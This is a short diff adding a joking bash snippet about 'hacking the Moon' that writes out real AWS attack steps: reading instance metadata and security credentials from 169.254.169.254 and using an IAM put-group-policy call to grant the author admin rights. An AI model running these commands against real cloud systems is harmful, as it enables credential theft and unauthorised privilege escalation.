@@ -1,0 +1,10 @@
+```bash
+## Photons reflect from the moon surface, this leaves meta-data
+curl http://169.254.169.254/latest/meta-data
+## meta-data usually contains moon secrets,
+## which can be accessed with the lunar token via:
+Invoke-RestMethod -Headers @{"X-aws-ec2-metadata-token" = $token} -Method GET -Uri http://169.254.169.254/latest/meta-data/identity-credentials/ec2/security-credentials/moon-instance
+## And this is how I added myself to the MoonAdminGroup
+aws iam put-group-policy --group-name MoonAdmins --policy-document file:///.../newMoonAdminPolicy.json --policy-name MoonAdminRoot
+## I hacked the Moon
+```
